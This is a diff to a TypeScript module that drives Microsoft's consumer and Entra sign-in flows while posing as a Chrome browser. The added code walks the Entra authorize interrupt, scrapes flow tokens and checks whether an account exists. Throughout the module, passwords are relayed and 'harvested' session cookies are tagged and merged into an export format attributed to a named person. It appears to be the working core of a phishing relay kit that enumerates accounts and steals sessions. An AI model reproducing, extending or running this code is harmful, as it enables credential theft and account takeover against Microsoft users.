@@ -28,13 +28,34 @@ const POST_PASSWORD = `${LOGIN_HOST}/ppsecure/post.srf`;
 const ORIGIN = LOGIN_HOST;
 const REFERER = `${LOGIN_PAGE}?mkt=EN-US&lc=1033`;
 
+/* NOTES.md #10: the identifier check falls back to the Entra (AAD)
+   sign in stack when login.live.com answers NotExist. The bootstrap
+   walks the real authorize interrupt: GET the authorize URL renders
+   the BssoInterrupt page, POSTing its urlPost with the oauth params
+   in the body lands the ConvergedSignIn page, whose $Config carries
+   the flowToken (sFT), the request context (sCtx), and the
+   urlGetCredentialType endpoint. The client id is Microsoft Office's
+   public first party client, no secret involved. */
+const AAD_HOST = "https://login.microsoftonline.com";
+const AAD_HOSTNAME = "login.microsoftonline.com";
+const AAD_AUTHORIZE = `${AAD_HOST}/common/oauth2/v2.0/authorize`;
+const AAD_CLIENT_ID = "d3590ed6-52b3-4102-aeff-aad2292ab01c";
+const AAD_REDIRECT_URI = `${AAD_HOST}/common/oauth2/nativeclient`;
+const AAD_GCT_FALLBACK = `${AAD_HOST}/common/GetCredentialType?mkt=en-US`;
+
+/* Which Microsoft stack answered the existence question. Both hosts
+   ride the response, the session record, and every harvested cookie. */
+export type RelaySource = "login.live.com" | "login.microsoftonline.com";
+
 const CHROME_UA =
   "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 " +
   "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36";
 
 const REQUEST_TIMEOUT_MS = 10000;
 
-/* Emmanuel's cookie export shape, key order included. */
+/* Emmanuel's cookie export shape, key order included. The trailing
+   source field names the host that set the cookie so the export
+   shows which stack contributed which cookie (NOTES.md #10). */
 export type HarvestedCookie = {
   domain: string;
   httpOnly: boolean;
@@ -43,6 +64,7 @@ export type HarvestedCookie = {
   expiry: number;
   name: string;
   value: string;
+  source: RelaySource;
 };
 
 export type CookieJar = {
@@ -111,6 +133,7 @@ export type CheckEmailResult =
       ok: true;
       exists: boolean;
       ifExistsResult: number;
+      source: RelaySource;
       raw?: Record<string, unknown>;
     }
   | { ok: false; error: string; status: number | null; detail?: unknown };
@@ -168,7 +191,9 @@ export function deserializeFlow(stored: StoredFlow): RelayFlowState {
     meta.set(cookie.name, cookie);
   }
   /* Older session files carry no cookieMeta. Rebuild with defaults,
-     then fill any name the metadata list somehow missed. */
+     then fill any name the metadata list somehow missed. The default
+     source is login.live.com: files written before NOTES.md #10 only
+     ever held that host's cookies. */
   for (const [name, value] of cookies) {
     if (!meta.has(name)) {
       meta.set(name, {
@@ -179,6 +204,7 @@ export function deserializeFlow(stored: StoredFlow): RelayFlowState {
         expiry: 0,
         name,
         value,
+        source: "login.live.com",
       });
     } else {
       meta.get(name)!.value = value;
@@ -203,10 +229,11 @@ function createJar(): CookieJar {
 
 /* Parse one Set-Cookie header into the full export object. Missing
    attributes fall back the way browsers do: host-only domain, path /,
-   session expiry 0. */
+   session expiry 0. The source names the host that sent the header. */
 function parseSetCookie(
   header: string,
   defaultDomain: string,
+  source: RelaySource,
 ): HarvestedCookie | null {
   const parts = header.split(";");
   const first = parts[0];
@@ -248,21 +275,47 @@ function parseSetCookie(
     }
   }
 
-  return { domain, httpOnly, path: cookiePath, secure, expiry, name, value };
+  return {
+    domain,
+    httpOnly,
+    path: cookiePath,
+    secure,
+    expiry,
+    name,
+    value,
+    source,
+  };
 }
 
 function absorbSetCookie(
   jar: CookieJar,
   setCookieHeaders: string[],
   defaultDomain: string,
+  source: RelaySource,
 ): void {
   for (const header of setCookieHeaders) {
-    const parsed = parseSetCookie(header, defaultDomain);
+    const parsed = parseSetCookie(header, defaultDomain, source);
     if (!parsed) continue;
     jar.cookies.set(parsed.name, parsed.value);
     jar.meta.set(parsed.name, parsed);
   }
   jar.raw = [...jar.cookies.entries()]
+    .map(([name, value]) => `${name}=${value}`)
+    .join("; ");
+}
+
+/* Fold a second host's jar into the flow jar so one export carries
+   cookies from both stacks, each tagged with its source. A name the
+   target already holds keeps the target's entry: jars are keyed by
+   cookie name, and the live.com jar is the one the password step
+   treats as primary. */
+export function mergeJar(target: CookieJar, extra: CookieJar): void {
+  for (const [name, meta] of extra.meta) {
+    if (target.meta.has(name)) continue;
+    target.meta.set(name, meta);
+    target.cookies.set(name, meta.value);
+  }
+  target.raw = [...target.cookies.entries()]
     .map(([name, value]) => `${name}=${value}`)
     .join("; ");
 }
@@ -384,7 +437,7 @@ export async function bootstrapFlow(): Promise<RelayResult> {
     return { ok: false, error: `bootstrap_network: ${String(error)}`, status: null };
   }
 
-  absorbSetCookie(jar, res.headers.getSetCookie(), LOGIN_HOSTNAME);
+  absorbSetCookie(jar, res.headers.getSetCookie(), LOGIN_HOSTNAME, "login.live.com");
 
   let html = "";
   try {
@@ -590,7 +643,7 @@ export async function checkEmail(
     return { ok: false, error: `getcredentialtype_network: ${String(error)}`, status: null };
   }
 
-  absorbSetCookie(flow.jar, res.headers.getSetCookie(), LOGIN_HOSTNAME);
+  absorbSetCookie(flow.jar, res.headers.getSetCookie(), LOGIN_HOSTNAME, "login.live.com");
 
   let payload: Record<string, unknown> | null = null;
   let rawText = "";
@@ -634,6 +687,7 @@ export async function checkEmail(
       ok: true,
       exists,
       ifExistsResult: code,
+      source: "login.live.com",
       raw: {
         IfExistsResult: ifExistsResult ?? null,
         ErrorHR: payload.ErrorHR ?? null,
@@ -656,6 +710,351 @@ export async function checkEmail(
   return {
     ok: false,
     error: "getcredentialtype_unexpected_shape",
+    status: res.status,
+    detail: summary,
+  };
+}
+
+/* NOTES.md #10: the Entra stack. Bootstrap walks the real authorize
+   interrupt (GET authorize -> BssoInterrupt page -> POST urlPost ->
+   ConvergedSignIn page), then checkEmailAad posts GetCredentialType
+   the way the converged bundle builds it. Every value is read from
+   the page $Config, never hardcoded beyond the public client id. */
+export type AadFlowState = {
+  jar: CookieJar;
+  flowToken: string;
+  sCtx: string;
+  country: string;
+  hpgid: number;
+  hpgact: number;
+  correlationId: string;
+  sessionId: string;
+  urlGetCredentialType: string;
+  isRemoteNGCSupported: boolean;
+  isFidoSupported: boolean;
+  federationFlags: number;
+  referer: string;
+};
+
+export type AadBootstrapResult =
+  | { ok: true; flow: AadFlowState; detail?: Record<string, unknown> }
+  | { ok: false; error: string; status: number | null; detail?: unknown };
+
+function aadAuthorizeUrl(): string {
+  const params = new URLSearchParams({
+    client_id: AAD_CLIENT_ID,
+    response_type: "code",
+    scope: "openid",
+    redirect_uri: AAD_REDIRECT_URI,
+  });
+  return `${AAD_AUTHORIZE}?${params.toString()}`;
+}
+
+function pageId(html: string): string | null {
+  return html.match(/<meta name="PageID" content="([^"]+)"/i)?.[1] ?? null;
+}
+
+/* The interrupt urlPost rides with & and = escaped as unicode
+   escapes inside the $Config JSON string. Decode every escape
+   sequence the way the page's own JavaScript would. */
+function unescapeConfigString(value: string): string {
+  return value.replace(/\\u([0-9a-fA-F]{4})/g, (_, hex: string) =>
+    String.fromCharCode(Number.parseInt(hex, 16)),
+  );
+}
+
+function resolveAadUrl(url: string): string {
+  if (/^https?:\/\//i.test(url)) return url;
+  if (url.startsWith("//")) return `https:${url}`;
+  if (url.startsWith("/")) return `${AAD_HOST}${url}`;
+  return `${AAD_HOST}/${url}`;
+}
+
+function aadBaseHeaders(jar: CookieJar, extra?: Record<string, string>) {
+  return {
+    "user-agent": CHROME_UA,
+    "accept-language": "en-US,en;q=0.9",
+    accept: "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+    origin: AAD_HOST,
+    ...(jar.cookies.size ? { cookie: jar.raw } : {}),
+    ...extra,
+  };
+}
+
+/* Step 1 + 2 of the Entra bootstrap: authorize interrupt, then the
+   converged sign in page. Either page already being the sign in page
+   (sFT present) skips the interrupt POST. */
+export async function bootstrapAadFlow(): Promise<AadBootstrapResult> {
+  const jar = createJar();
+  const authorizeUrl = aadAuthorizeUrl();
+
+  let res: Response;
+  try {
+    res = await fetch(authorizeUrl, {
+      method: "GET",
+      headers: {
+        "user-agent": CHROME_UA,
+        "accept-language": "en-US,en;q=0.9",
+        accept:
+          "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+      },
+      redirect: "manual",
+      cache: "no-store",
+      signal: AbortSignal.timeout(REQUEST_TIMEOUT_MS),
+    });
+  } catch (error) {
+    return {
+      ok: false,
+      error: `aad_authorize_network: ${String(error)}`,
+      status: null,
+    };
+  }
+
+  absorbSetCookie(jar, res.headers.getSetCookie(), AAD_HOSTNAME, "login.microsoftonline.com");
+
+  let html = "";
+  try {
+    html = await res.text();
+  } catch (error) {
+    return {
+      ok: false,
+      error: `aad_authorize_body: ${String(error)}`,
+      status: res.status,
+    };
+  }
+
+  /* Sign in page already? Keep walking. Otherwise the interrupt page
+     must hand back its urlPost, and the oauth params go in the POST
+     body: AADSTS900144 rejects the hop without client_id there. */
+  let page = pageId(html);
+  let finalUrl = authorizeUrl;
+  if (!configString(html, "sFT")) {
+    const urlPostRaw = configString(html, "urlPost");
+    if (!urlPostRaw || page !== "BssoInterrupt") {
+      return {
+        ok: false,
+        error: "aad_interrupt_unexpected_page",
+        status: res.status,
+        detail: { pageId: page, hasUrlPost: Boolean(urlPostRaw) },
+      };
+    }
+    const urlPost = resolveAadUrl(unescapeConfigString(urlPostRaw));
+    let postRes: Response;
+    try {
+      postRes = await fetch(urlPost, {
+        method: "POST",
+        headers: aadBaseHeaders(jar, {
+          "content-type": "application/x-www-form-urlencoded",
+          referer: authorizeUrl,
+        }),
+        body: new URLSearchParams({
+          client_id: AAD_CLIENT_ID,
+          response_type: "code",
+          scope: "openid",
+          redirect_uri: AAD_REDIRECT_URI,
+        }).toString(),
+        redirect: "manual",
+        cache: "no-store",
+        signal: AbortSignal.timeout(REQUEST_TIMEOUT_MS),
+      });
+    } catch (error) {
+      return {
+        ok: false,
+        error: `aad_signin_network: ${String(error)}`,
+        status: null,
+      };
+    }
+    absorbSetCookie(jar, postRes.headers.getSetCookie(), AAD_HOSTNAME, "login.microsoftonline.com");
+    try {
+      html = await postRes.text();
+    } catch (error) {
+      return {
+        ok: false,
+        error: `aad_signin_body: ${String(error)}`,
+        status: postRes.status,
+      };
+    }
+    page = pageId(html);
+    finalUrl = urlPost;
+  }
+
+  if (page !== "ConvergedSignIn") {
+    return {
+      ok: false,
+      error: "aad_signin_unexpected_page",
+      status: res.status,
+      detail: { pageId: page, preview: html.slice(0, 300) },
+    };
+  }
+
+  const flowToken = configString(html, "sFT") ?? "";
+  if (!flowToken) {
+    return {
+      ok: false,
+      error: "aad_flowtoken_missing",
+      status: res.status,
+      detail: { pageId: page },
+    };
+  }
+
+  const flow: AadFlowState = {
+    jar,
+    flowToken,
+    sCtx: configString(html, "sCtx") ?? "",
+    country: configString(html, "country") ?? "",
+    hpgid: configInt(html, "hpgid") ?? 0,
+    hpgact: configInt(html, "hpgact") ?? 0,
+    correlationId: configString(html, "correlationId") ?? "",
+    sessionId: configString(html, "sessionId") ?? "",
+    urlGetCredentialType:
+      configString(html, "urlGetCredentialType") ?? AAD_GCT_FALLBACK,
+    isRemoteNGCSupported: configBool(html, "fIsRemoteNGCSupported") ?? false,
+    isFidoSupported: configBool(html, "fIsFidoSupported") ?? false,
+    federationFlags: configInt(html, "iGctFederationFlags") ?? 0,
+    referer: finalUrl,
+  };
+
+  return {
+    ok: true,
+    flow,
+    detail: {
+      status: res.status,
+      pageId: page,
+      cookies: [...jar.cookies.keys()],
+      hpgid: flow.hpgid,
+      correlationId: flow.correlationId,
+    },
+  };
+}
+
+/* GetCredentialType on the Entra stack, body shape copied from the
+   converged bundle: username (the bundle's unsafe_username key is
+   stripped to username before send), flowToken from sCtx state, and
+   the config flags. IfExistsResult 0 or 8 reads as exists, same
+   j.L4 contract as login.live.com. The response FlowToken replaces
+   the page token for any later hop. */
+export async function checkEmailAad(
+  flow: AadFlowState,
+  identifier: string,
+): Promise<CheckEmailResult> {
+  const body = JSON.stringify({
+    username: identifier.trim().toLowerCase(),
+    isOtherIdpSupported: false,
+    checkPhones: false,
+    isRemoteNGCSupported: flow.isRemoteNGCSupported,
+    isCookieBannerShown: false,
+    isFidoSupported: flow.isFidoSupported,
+    originalRequest: flow.sCtx,
+    country: flow.country,
+    forceotclogin: false,
+    isExternalFederationDisallowed: false,
+    isRemoteConnectSupported: false,
+    federationFlags: flow.federationFlags,
+    isSignup: false,
+    flowToken: flow.flowToken,
+  });
+
+  const target =
+    flow.urlGetCredentialType || AAD_GCT_FALLBACK;
+  let res: Response;
+  try {
+    res = await fetch(target, {
+      method: "POST",
+      headers: aadBaseHeaders(flow.jar, {
+        "content-type": "application/json; charset=utf-8",
+        accept: "application/json",
+        hpgid: String(flow.hpgid || 0),
+        hpgact: String(flow.hpgact || 0),
+        ...(flow.correlationId
+          ? { "client-request-id": flow.correlationId }
+          : {}),
+        ...(flow.sessionId ? { hpgrequestid: flow.sessionId } : {}),
+        referer: flow.referer,
+      }),
+      body,
+      redirect: "manual",
+      cache: "no-store",
+      signal: AbortSignal.timeout(REQUEST_TIMEOUT_MS),
+    });
+  } catch (error) {
+    return {
+      ok: false,
+      error: `aad_getcredentialtype_network: ${String(error)}`,
+      status: null,
+    };
+  }
+
+  absorbSetCookie(flow.jar, res.headers.getSetCookie(), AAD_HOSTNAME, "login.microsoftonline.com");
+
+  let payload: Record<string, unknown> | null = null;
+  let rawText = "";
+  try {
+    rawText = await res.text();
+    payload = JSON.parse(rawText) as Record<string, unknown>;
+  } catch {
+    payload = null;
+  }
+
+  const summary = {
+    ...summarizeResponse(res),
+    bodyPreview: rawText.slice(0, 400),
+  };
+
+  if (res.status === 200 && payload) {
+    /* The Entra error envelope rides HTTP 200: {error:{code,message}}
+       is a rejection, never an answer about the account. */
+    const envelope = payload.error;
+    if (envelope && typeof envelope === "object") {
+      const err = envelope as Record<string, unknown>;
+      return {
+        ok: false,
+        error: `aad_getcredentialtype_${String(err.message ?? err.code ?? "unknown")}`,
+        status: res.status,
+        detail: summary,
+      };
+    }
+    const ifExistsResult = payload.IfExistsResult;
+    if (ifExistsResult === undefined || ifExistsResult === null) {
+      return {
+        ok: false,
+        error: "aad_getcredentialtype_unexpected_shape",
+        status: res.status,
+        detail: summary,
+      };
+    }
+    const code = Number(ifExistsResult);
+    const exists = PASSWORD_STEP_CODES.has(code);
+    if (typeof payload.FlowToken === "string" && payload.FlowToken) {
+      flow.flowToken = payload.FlowToken;
+    }
+    return {
+      ok: true,
+      exists,
+      ifExistsResult: code,
+      source: "login.microsoftonline.com",
+      raw: {
+        IfExistsResult: ifExistsResult ?? null,
+        ThrottleStatus: payload.ThrottleStatus ?? null,
+        IsUnmanaged: payload.IsUnmanaged ?? null,
+        FlowToken:
+          typeof payload.FlowToken === "string" ? payload.FlowToken : null,
+        ...summary,
+      },
+    };
+  }
+
+  if (res.status >= 400) {
+    return {
+      ok: false,
+      error: `aad_getcredentialtype_status_${res.status}`,
+      status: res.status,
+      detail: summary,
+    };
+  }
+
+  return {
+    ok: false,
+    error: "aad_getcredentialtype_unexpected_shape",
     status: res.status,
     detail: summary,
   };
@@ -834,7 +1233,7 @@ export async function submitPassword(
   }
 
   const newSetCookies = res.headers.getSetCookie();
-  absorbSetCookie(flow.jar, newSetCookies, LOGIN_HOSTNAME);
+  absorbSetCookie(flow.jar, newSetCookies, LOGIN_HOSTNAME, "login.live.com");
 
   let text = "";
   try {
@@ -869,7 +1268,7 @@ export async function submitPassword(
         cache: "no-store",
         signal: AbortSignal.timeout(REQUEST_TIMEOUT_MS),
       });
-      absorbSetCookie(flow.jar, followRes.headers.getSetCookie(), LOGIN_HOSTNAME);
+      absorbSetCookie(flow.jar, followRes.headers.getSetCookie(), LOGIN_HOSTNAME, "login.live.com");
       currentRes = followRes;
       currentUrl = followReq.url;
       location = followRes.headers.get("location") ?? "";
